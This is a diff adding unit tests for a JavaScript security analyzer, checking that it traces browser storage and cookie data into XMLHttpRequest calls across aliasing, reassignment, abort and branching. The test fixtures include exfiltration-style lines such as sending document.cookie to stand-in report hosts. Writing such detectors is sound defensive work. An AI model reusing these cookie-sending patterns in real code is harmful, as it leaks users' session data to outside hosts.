@@ -261,6 +261,92 @@ test('flow pairs: native keyboard event receivers are distinct from local emitte
     local.addEventListener('change', ({target: {value}}) => { ${postFixture('value')} });`);
 });
 
+const xhrFixture = 'let xhr = new XMLHttpRequest();';
+const alternateReportURL = 'https://other.example.test/report';
+const openFixture = (receiver = 'xhr', method = 'POST', destination = JSON.stringify(reportURL)) =>
+  `${receiver}.open('${method}', ${destination});`;
+const sendFixture = (receiver = 'xhr', body = fixtureValue) => `${receiver}.send(${body});`;
+
+function expectXHRFlows(source, destinations = []) {
+  const report = analyze(source);
+  assert.ok(ids(report).includes('network-request'), source);
+  const finding = report.findings.find(({ id }) => id === 'data-exfiltration');
+  const occurrences = finding?.evidence.occurrences ?? [];
+  assert.equal(occurrences.length, destinations.length, source);
+  occurrences.forEach(({ detail }, index) => {
+    const match = /^browser storage → (.+) \(XMLHttpRequest\)$/.exec(detail);
+    assert.ok(match, source);
+    assert.deepEqual(match[1].split(', ').sort(), [...destinations[index]].sort(), source);
+  });
+}
+
+test('XHR flow pairs: stable aliases share the same instance and reassignment starts a new one', () => {
+  expectXHRFlows(xhrFixture + openFixture() + sendFixture(), [[reportURL]]);
+  const aliased = xhrFixture + 'const alias = xhr;';
+  expectXHRFlows(aliased + openFixture('alias') + sendFixture(), [[reportURL]]);
+  expectXHRFlows(aliased + openFixture() + sendFixture('alias'), [[reportURL]]);
+
+  const fresh = openFixture() + 'xhr = new XMLHttpRequest();';
+  expectXHRFlows(xhrFixture + fresh + sendFixture());
+  expectXHRFlows(aliased + fresh + sendFixture('alias'), [[reportURL]]);
+  expectXHRFlows(aliased + openFixture() + 'if (replace) { xhr = new XMLHttpRequest(); }' + sendFixture('alias'),
+    [[reportURL]]);
+  expectXHRFlows(xhrFixture + fresh + openFixture('xhr', 'POST', JSON.stringify(alternateReportURL)) + sendFixture(),
+    [[alternateReportURL]]);
+  expectXHRFlows(xhrFixture + openFixture() + 'xhr = { send() {} };' + sendFixture());
+  expectXHRFlows("let xhr = new WebSocket('wss://example.test/report'); xhr = new XMLHttpRequest();" + sendFixture());
+});
+
+test('XHR flow pairs: send needs an earlier open and a second send needs a reopen', () => {
+  expectXHRFlows(xhrFixture + openFixture() + sendFixture(), [[reportURL]]);
+  expectXHRFlows(xhrFixture + sendFixture() + openFixture());
+  expectXHRFlows(xhrFixture + sendFixture() + `if (enabled) { ${openFixture()} }`);
+  expectXHRFlows(xhrFixture + openFixture() + sendFixture('xhr', "'ready'") + sendFixture());
+  expectXHRFlows(xhrFixture + openFixture() + sendFixture('xhr', "'ready'") + openFixture() + sendFixture(),
+    [[reportURL]]);
+  const opaque = analyze(xhrFixture + 'new RequestWrapper(xhr); xhr.send(document.cookie);');
+  const finding = opaque.findings.find(({ id }) => id === 'data-exfiltration');
+  assert.deepEqual(finding?.evidence.occurrences.map(({ detail }) => detail), [
+    'cookies → a destination built at run time (XMLHttpRequest)',
+  ]);
+  const conditionalAlias = analyze(xhrFixture + `const alias = enabled ? xhr : {};
+    alias.open('POST', ${JSON.stringify(reportURL)}); xhr.send(document.cookie);`);
+  assert.ok(ids(conditionalAlias).includes('data-exfiltration'));
+});
+
+test('XHR flow pairs: abort before the first send differs from abort of a sent request', () => {
+  expectXHRFlows(xhrFixture + openFixture() + 'xhr.abort();' + sendFixture(), [[reportURL]]);
+  const sent = xhrFixture + 'const alias = xhr;' + openFixture() + sendFixture('xhr', "'ready'");
+  expectXHRFlows(sent + 'alias.abort();' + sendFixture());
+  expectXHRFlows(sent + 'alias.abort();' + openFixture('alias', 'POST', JSON.stringify(alternateReportURL)) + sendFixture(),
+    [[alternateReportURL]]);
+});
+
+test('XHR flow pairs: GET and HEAD carry URL values while ignoring a send body', () => {
+  expectXHRFlows(xhrFixture + openFixture() + sendFixture(), [[reportURL]]);
+  for (const method of ['GET', 'head']) {
+    expectXHRFlows(xhrFixture + openFixture('xhr', method) + sendFixture());
+    const urlValue = `${JSON.stringify(reportURL + '?value=')} + encodeURIComponent(${fixtureValue})`;
+    expectXHRFlows(xhrFixture + openFixture('xhr', method, urlValue) + sendFixture('xhr', "'ready'"), [[reportURL]]);
+  }
+  const get = openFixture('xhr', 'GET');
+  const post = openFixture('xhr', 'POST', JSON.stringify(alternateReportURL));
+  expectXHRFlows(`${xhrFixture} if (enabled) { ${get} } else { ${post} } ${sendFixture()}`, [[alternateReportURL]]);
+});
+
+test('XHR flow pairs: conditional destinations are retained and sequential opens select only the last', () => {
+  const first = openFixture();
+  const second = openFixture('xhr', 'POST', JSON.stringify(alternateReportURL));
+  expectXHRFlows(xhrFixture + first + second + sendFixture(), [[alternateReportURL]]);
+  expectXHRFlows(`${xhrFixture} if (enabled) { ${first} } else { ${second} } ${sendFixture()}`,
+    [[reportURL, alternateReportURL]]);
+  const initial = openFixture('xhr', 'POST', "'https://initial.example.test/report'");
+  expectXHRFlows(`${xhrFixture}${initial} if (enabled) { ${first} } else { ${second} } ${sendFixture()}`,
+    [[reportURL, alternateReportURL]]);
+  expectXHRFlows(`${xhrFixture} if (enabled) { ${first} } ${`if (alternate) { ${second} }`.repeat(8)} ${sendFixture()}`,
+    [[reportURL, alternateReportURL]]);
+});
+
 test('benign: plain code with no signals stays none', () => {
   const report = analyze('const total = items.reduce((sum, item) => sum + item.price, 0);');
   assert.equal(report.risk, 'none');
